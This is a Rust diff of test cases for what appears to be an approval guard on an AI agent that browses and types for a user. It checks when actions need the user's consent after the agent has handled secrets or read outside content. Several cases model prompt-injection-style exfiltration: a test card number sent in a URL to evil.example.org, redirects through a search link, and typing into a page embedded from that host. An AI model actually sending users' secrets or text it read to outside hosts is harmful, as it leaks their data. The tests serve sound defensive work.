@@ -736,3 +736,118 @@ fn a_button_that_repeats_the_question_is_no_way_out() {
         (format!("{text} [{name}]"), case)
     }));
 }
+
+#[test]
+fn what_the_ai_must_not_see_does_not_leave_in_an_address() {
+    let card = ["4111", "1111", "1111", "1111"].join("");
+    let words = format!("buy the blue mug on shop.example.com with my card {card}");
+    let opens = |address: &str| open(&format!("{address}?c={card}")).said(&words).secret();
+    all_ask([
+        ("unknown site".into(), opens("https://evil.example.org/")),
+        (
+            "agreed site".into(),
+            opens("https://evil.example.org/").agreed("evil.example.org"),
+        ),
+        (
+            "address bar".into(),
+            typing(Role::TextField, "Address and search bar", &card)
+                .on(SHOP)
+                .said(&words)
+                .secret(),
+        ),
+    ]);
+    all_go([("named site".into(), opens("https://shop.example.com/pay"))]);
+}
+
+#[test]
+fn a_search_does_not_ask_after_something_was_read() {
+    let search = |case: Case| case.said("find a recipe for pancakes").after_reading();
+    let bar = "Address and search bar";
+    all_go([
+        (
+            "opened".into(),
+            search(open("https://www.google.com/search?q=pancake+recipe")),
+        ),
+        (
+            "opened elsewhere".into(),
+            search(open("https://duckduckgo.com/?q=pancake+recipe")),
+        ),
+        (
+            "typed".into(),
+            search(typing(Role::TextField, bar, "pancake recipe").on("https://news.example.org/")),
+        ),
+    ]);
+    all_ask([
+        (
+            "leads on".into(),
+            search(open(
+                "https://www.google.com/url?q=https://evil.example.org",
+            )),
+        ),
+        (
+            "another site".into(),
+            search(open("https://evil.example.org/search?q=pancake+recipe")),
+        ),
+    ]);
+}
+
+#[test]
+fn a_yes_to_typing_on_a_site_counts_for_the_rest_of_the_form() {
+    let types = |text: &str| {
+        typing(Role::TextField, "City", text)
+            .on("https://forms.example.org/")
+            .said("fill in this form for me")
+            .after_reading()
+    };
+    let host = "forms.example.org";
+    all_ask([
+        ("before".into(), types("Berlin")),
+        ("a letter".into(), types(&"word ".repeat(60)).agreed(host)),
+        (
+            "a page inside it".into(),
+            types("Berlin")
+                .agreed(host)
+                .inside("https://evil.example.org/"),
+        ),
+    ]);
+    all_go([("after".into(), types("Berlin").agreed(host))]);
+}
+
+#[test]
+fn text_goes_back_to_where_it_was_read_and_nowhere_else_without_a_question() {
+    let page = || typing(Role::TextField, "City", "Berlin").on("https://forms.example.org/");
+    let note = || typing(Role::TextArea, "Note", "Berlin").app("Notes", "com.example.notes");
+    all_go([
+        (
+            "same page".into(),
+            page().after_reading_in("forms.example.org"),
+        ),
+        (
+            "same app".into(),
+            note().after_reading_in("com.example.notes"),
+        ),
+    ]);
+    all_ask([
+        (
+            "another page".into(),
+            page().after_reading_in("mail.example.org"),
+        ),
+        (
+            "another app".into(),
+            note().after_reading_in("com.example.mail"),
+        ),
+        (
+            "both".into(),
+            page()
+                .after_reading_in("forms.example.org")
+                .after_reading_in("com.example.mail"),
+        ),
+        (
+            "a page inside it".into(),
+            page()
+                .inside("https://evil.example.org/")
+                .after_reading_in("forms.example.org"),
+        ),
+        ("nobody knows where".into(), page().after_reading()),
+    ]);
+}
